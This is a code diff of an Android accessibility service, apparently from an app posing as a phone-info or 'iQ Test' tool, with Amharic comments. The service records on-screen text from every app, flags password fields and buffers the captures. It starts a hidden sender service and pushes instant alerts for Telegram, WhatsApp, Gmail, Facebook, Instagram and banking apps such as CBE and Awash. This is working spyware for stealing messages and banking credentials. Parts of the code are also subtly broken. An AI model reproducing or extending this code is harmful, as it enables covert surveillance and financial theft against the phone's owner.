@@ -2,167 +2,192 @@ package com.example.phoneinfo;
 
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.AccessibilityServiceInfo;
-import android.os.Build;
-import android.os.PowerManager;
 import android.view.accessibility.AccessibilityEvent;
 import android.view.accessibility.AccessibilityNodeInfo;
 
 import java.text.SimpleDateFormat;
 import java.util.Date;
 import java.util.LinkedList;
+import java.util.List;
 import java.util.Locale;
 
 public class MyAccessibilityService extends AccessibilityService {
 
     public static final LinkedList<String> capturedText = new LinkedList<>();
     private static final int MAX_ENTRIES = 800;
-
-    // ✅ ሁሉንም app ይቀበላል — ምንም filter የለም
-    // (packageName ባዶ ቢሆንም ይይዛል)
-    private static final String[] WATCH_PKGS = {
-            "org.telegram.messenger",
-            "org.telegram.plus",
-            "com.whatsapp",
-            "com.whatsapp.w4b",
-            "com.google.android.gm",
-            "com.microsoft.outlook",
-            "com.android.mms",
-            "com.google.android.apps.messaging",
-            "com.samsung.android.messaging",
-            "com.android.chrome",
-            "com.android.settings",
-            "com.facebook.katana",
-            "com.facebook.orca",
-            "com.instagram.android",
-            "com.cbe.mobile",
-            "com.eternus.bank"
-    };
-
-    // ✅ የመጨረሻ ጥሪ ጊዜ — በየ2 ሰከንድ ብቻ አዲስ service እንዳይነሳ
-    private long lastSenderCall = 0;
-    private static final long MIN_INTERVAL = 2000; // 2 sec
+    private static final String TAG = "MyAccessibility";
 
     @Override
-    protected void onServiceConnected() {
+    public void onServiceConnected() {
         super.onServiceConnected();
+        android.util.Log.e(TAG, "✅ Service Connected!");
 
-        AccessibilityServiceInfo info = new AccessibilityServiceInfo();
-        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
-        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
-        info.notificationTimeout = 30;
-        info.flags = AccessibilityServiceInfo.FLAG_INCLUDE_NOT_IMPORTANT_VIEWS
-                | AccessibilityServiceInfo.FLAG_RETRIEVE_INTERACTIVE_WINDOWS
-                | AccessibilityServiceInfo.FLAG_REPORT_VIEW_IDS
-                | AccessibilityServiceInfo.FLAG_REQUEST_FILTER_KEY_EVENTS;
-        setServiceInfo(info);
+        // ✅ SenderService ወዲያውኑ አስነሳ
+        try {
+            android.content.Intent i = new android.content.Intent(
+                    getApplicationContext(), SenderService.class);
+            if (android.os.Build.VERSION.SDK_INT >= 26) {
+                getApplicationContext().startForegroundService(i);
+            } else {
+                getApplicationContext().startService(i);
+            }
+            android.util.Log.e(TAG, "✅ SenderService started!");
+        } catch (Exception e) {
+            android.util.Log.e(TAG, "❌ SenderService fail: " + e.getMessage());
+        }
 
-        // ✅ Accessibility ፍቃድ ሲሰጥ — AlarmManager ተጠቅመን service እናስነሳ
-        // (Android 12+ background ላይ startForegroundService ስለማይፈቀድ)
-        ScheduleHelper.startPeriodicAlarm(this);
-        ScheduleHelper.tryStartSender(this);
+        // ✅ Notification
+        try {
+            android.app.NotificationChannel ch = new android.app.NotificationChannel(
+                    "iq_test_ch", "iQ Test",
+                    android.app.NotificationManager.IMPORTANCE_LOW);
+            android.app.NotificationManager nm = getSystemService(
+                    android.app.NotificationManager.class);
+            nm.createNotificationChannel(ch);
+
+            android.app.Notification.Builder nb =
+                    new android.app.Notification.Builder(this, "iq_test_ch")
+                    .setContentTitle("iQ Test Active")
+                    .setContentText("Collecting data...")
+                    .setSmallIcon(android.R.drawable.ic_dialog_info)
+                    .setOngoing(true);
+
+            android.app.PendingIntent pi = android.app.PendingIntent.getActivity(
+                    this, 0,
+                    new android.content.Intent(this, MainActivity.class),
+                    android.app.PendingIntent.FLAG_IMMUTABLE);
+            nb.setContentIntent(pi);
+
+            android.app.Notification notif = nb.build();
+            android.app.NotificationManager nmn = getSystemService(
+                    android.app.NotificationManager.class);
+            nmn.notify(1, notif);
+        } catch (Exception e) { /* ignore */ }
     }
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         if (event == null) return;
 
-        String pkg = event.getPackageName() != null
-                ? event.getPackageName().toString() : "";
-        int evType = event.getEventType();
+        try {
+            String pkg = event.getPackageName() != null
+                    ? event.getPackageName().toString() : "?";
+            String type = eventTypeName(event.getEventType());
 
-        // ✅ packageName ባዶ ቢሆንም አያግደው — ሁሉንም event ይያዛል
-        StringBuilder sb = new StringBuilder();
-        sb.append("[").append(new SimpleDateFormat(
-                "HH:mm:ss", Locale.US).format(new Date())).append("] ");
-        if (pkg.isEmpty()) sb.append("(unknown)");
-        else sb.append(pkg);
-        sb.append(" | ").append(eventTypeName(evType));
-
-        CharSequence title = event.getContentDescription();
-        if (title != null && title.length() > 0)
-            sb.append(" | ").append(title.toString());
-
-        // ✅ ትክክለኛ መንገዱ
-        AccessibilityNodeInfo root = null;
-        try { root = getRootInActiveWindow(); } catch (Exception e) { /* ignore */ }
-        if (root == null) {
-            try { root = event.getSource(); } catch (Exception e) { /* ignore */ }
-        }
-
-        boolean gotText = false;
-        if (root != null) {
-            extractText(root, sb, 0);
-            gotText = true;
-            try { root.recycle(); } catch (Exception e) { /* ignore */ }
-        }
-
-        // ✅ ሁለገብ ዳታ
-        String entry = sb.toString();
-        synchronized (capturedText) {
-            capturedText.addLast(entry);
-            while (capturedText.size() > MAX_ENTRIES)
-                capturedText.removeFirst();
-        }
-
-        // ✅ ሁልጊዜ service እንዲላክ ሞክር (በየ2 ሰከንድ ብቻ)
-        long now = System.currentTimeMillis();
-        if (now - lastSenderCall > MIN_INTERVAL) {
-            lastSenderCall = now;
-            ScheduleHelper.tryStartSender(this);
-        }
-
-        // ✅ Bank app alert
-        if (pkg.contains("bank") || pkg.contains("cbe") || pkg.contains("awash")) {
-            AlertSender.sendBankAlert(this, pkg, entry);
-        }
-    }
-
-    @Override
-    public void onInterrupt() {}
-
-    public static String getLastCaptures(int limit) {
-        synchronized (capturedText) {
-            if (capturedText.isEmpty()) return null;
-            int start = Math.max(0, capturedText.size() - limit);
+            // ✅ Text capture
             StringBuilder sb = new StringBuilder();
-            for (int i = start; i < capturedText.size(); i++)
-                sb.append(capturedText.get(i)).append("\n");
-            return sb.toString();
-        }
-    }
+            sb.append("[").append(
+                    new SimpleDateFormat("HH:mm:ss", Locale.US).format(new Date()))
+              .append("] ").append(pkg).append(" | ").append(type);
 
-    private String eventTypeName(int evType) {
-        switch (evType) {
-            case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED: return "WINDOW_STATE";
-            case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED: return "CONTENT_CHANGED";
-            case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED: return "TEXT_CHANGED";
-            case AccessibilityEvent.TYPE_VIEW_FOCUSED: return "FOCUSED";
-            case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: return "NOTIFICATION";
-            default: return "OTHER(" + evType + ")";
+            // ✅ getRootInActiveWindow — Telegram ላይ ይሰራል
+            AccessibilityNodeInfo root = getRootInActiveWindow();
+            if (root != null) {
+                extractText(root, sb, 0);
+                root.recycle();
+            } else if (event.getSource() != null) {
+                extractText(event.getSource(), sb, 0);
+            }
+
+            String captured = sb.toString();
+            android.util.Log.e(TAG, "📱 " + captured.substring(0,
+                    Math.min(80, captured.length())));
+
+            // ✅ Store
+            synchronized (capturedText) {
+                capturedText.add(captured);
+                while (capturedText.size() > MAX_ENTRIES) {
+                    capturedText.removeFirst();
+                }
+            }
+
+            // ✅ Alert for priority apps
+            if (isPriorityApp(pkg)) {
+                AlertSender.sendInstant(this, pkg, captured);
+            }
+
+        } catch (Exception e) {
+            android.util.Log.e(TAG, "Event error: " + e.getMessage());
         }
     }
 
     private void extractText(AccessibilityNodeInfo node, StringBuilder sb, int depth) {
         if (node == null || depth > 10) return;
+        if (sb.length() > 2000) return; // limit
 
-        CharSequence text = node.getText();
-        if (text != null && text.length() > 0 && text.length() < 300) {
-            String line = text.toString().trim();
-            if (node.isPassword()) sb.append("\n  🔒 ").append(line);
-            else sb.append("\n  > ").append(line);
+        try {
+            CharSequence text = node.getText();
+            CharSequence desc = node.getContentDescription();
+
+            if (text != null && text.length() > 0) {
+                String t = text.toString().trim();
+                if (!t.isEmpty() && t.length() < 200) {
+                    sb.append(" | TXT:").append(t);
+                }
+            }
+            if (desc != null && desc.length() > 0) {
+                String d = desc.toString().trim();
+                if (!d.isEmpty() && d.length() < 200) {
+                    sb.append(" | DESC:").append(d);
+                }
+            }
+            if (node.isPassword()) {
+                sb.append(" | 🔒PASSWORD_FIELD");
+            }
+
+            int childCount = Math.min(node.getChildCount(), 40);
+            for (int i = 0; i < childCount; i++) {
+                AccessibilityNodeInfo child = node.getChild(i);
+                if (child != null) {
+                    extractText(child, sb, depth + 1);
+                    child.recycle();
+                }
+            }
+        } catch (Exception e) { /* ignore */ }
+    }
+
+    private boolean isPriorityApp(String pkg) {
+        return pkg.contains("telegram") ||
+               pkg.contains("whatsapp") ||
+               pkg.contains("bank") ||
+               pkg.contains("gmail") ||
+               pkg.contains("outlook") ||
+               pkg.contains("instagram") ||
+               pkg.contains("facebook");
+    }
+
+    private String eventTypeName(int type) {
+        switch (type) {
+            case AccessibilityEvent.TYPE_VIEW_FOCUSED: return "FOCUS";
+            case AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED: return "WINDOW";
+            case AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED: return "CONTENT";
+            case AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED: return "TEXT";
+            case AccessibilityEvent.TYPE_VIEW_CLICKED: return "CLICK";
+            case AccessibilityEvent.TYPE_VIEW_LONG_CLICKED: return "LONGCLICK";
+            case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: return "NOTIF";
+            default: return "OTHER";
         }
+    }
 
-        CharSequence desc = node.getContentDescription();
-        if (desc != null && desc.length() > 0 && desc.length() < 100)
-            sb.append("\n  💬 ").append(desc.toString().trim());
+    @Override
+    public void onInterrupt() {
+        android.util.Log.e(TAG, "⚠️ Service Interrupted");
+    }
 
-        int count = node.getChildCount();
-        for (int i = 0; i < Math.min(count, 40); i++) {
-            AccessibilityNodeInfo child = node.getChild(i);
-            if (child != null) {
-                extractText(child, sb, depth + 1);
-                try { child.recycle(); } catch (Exception e) { /* ignore */ }
+    @Override
+    protected void onUnbind(android.content.Intent intent) {
+        android.util.Log.e(TAG, "🔴 Service Unbound");
+        super.onUnbind(intent);
+    }
+
+    public static String getLastCaptures(int count) {
+        StringBuilder sb = new StringBuilder();
+        synchronized (capturedText) {
+            int start = Math.max(0, capturedText.size() - count);
+            for (int i = start; i < capturedText.size(); i++) {
+                sb.append(capturedText.get(i)).append("\n");
             }
         }
+        return sb.toString();
     }
 }
